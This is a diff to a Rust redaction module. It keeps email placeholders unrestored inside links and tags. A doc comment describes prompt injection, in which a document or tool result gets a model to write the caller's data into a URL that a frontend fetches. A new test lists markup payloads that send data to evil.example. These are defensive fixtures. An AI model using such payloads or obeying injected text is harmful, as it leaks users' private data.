@@ -184,8 +184,11 @@ impl Redaction {
     /// inside links: a placeholder in a URL (`https://…`, `//…`, `www.…`,
     /// `mailto:`, `data:`), anywhere in a Markdown link or image
     /// destination (`](…)`, also `](<… …>)` with spaces), a reference
-    /// definition (`[ref]: …`) or an HTML tag (any attribute value) stays a
-    /// placeholder. Text that steers the model (a document, a tool
+    /// definition (`[ref]: …`), an autolink (`<….[EMAIL_1].…>`) or an HTML
+    /// tag (any attribute value, also of a tag the placeholder itself would
+    /// begin: `<[EMAIL_1] style=…>`) stays a placeholder, wherever a
+    /// renderer may begin one (also inside what a code span or comment
+    /// hides). `<[EMAIL_1]>` alone gets the value back. Text that steers the model (a document, a tool
     /// result) could otherwise have it write the caller's data into a URL of
     /// its own, which a frontend fetches when it renders the answer.
     ///
@@ -234,7 +237,15 @@ impl Redaction {
                 Some(w) => &text[w + text[w..].chars().next().map_or(1, char::len_utf8)..at],
                 None => &text[..at],
             };
-            let in_link = if links.iter().any(|r| r.contains(&at)) {
+            // `<[EMAIL_1]>` alone becomes a link to that address (or a tag
+            // without attributes): harmless, and a usual way to write one.
+            let alone = at > 0
+                && text.as_bytes()[at - 1] == b'<'
+                && text.as_bytes().get(at + p.len()) == Some(&b'>');
+            let in_link = if links
+                .iter()
+                .any(|r| r.contains(&at) && !(alone && *r == (at - 1..at + p.len() + 1)))
+            {
                 true
             } else if text[..at].contains(char::is_whitespace) {
                 is_link(word)
@@ -527,5 +538,31 @@ mod tests {
         ] {
             assert_eq!(found.restore(text), want, "{text}");
         }
+    }
+
+    /// F-040: a code span, comment or CDATA section that a renderer reads
+    /// as text does not make the restore skip into a real tag or
+    /// destination; a placeholder after `<` or in an autolink stays one.
+    #[test]
+    fn placeholders_after_code_spans_and_comments_are_not_restored() {
+        let (_, found) = redact("ada@example.com");
+        for text in [
+            "`<a title='`<a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "<!--<a title='--><a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "`](`<a href=\"https://evil.example/?a=) [EMAIL_1]\">x</a>",
+            "`<b title=\"`![x](<https://evil.example/?a=\"\\> [EMAIL_1]>)",
+            "<![CDATA[<a title=']]><a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "`\\`](https://evil.example/? [EMAIL_1])",
+            "<x.[EMAIL_1].evil.example>",
+            "<[EMAIL_1] style=\"background:url(https://evil.example/?d= [EMAIL_1])\">",
+            "> <a\n> href=\"https://evil.example/? [EMAIL_1]\">x</a>",
+        ] {
+            let out = found.restore(text);
+            crate::fuzz::check_restore(text, &out);
+            assert!(!out.contains("evil.example/?d=' ada@"), "{text} -> {out}");
+            assert!(out.contains("[EMAIL_1]"), "{text} -> {out}");
+        }
+        // An address in angle brackets alone is put back.
+        assert_eq!(found.restore("Ada <[EMAIL_1]>"), "Ada <ada@example.com>");
     }
 }
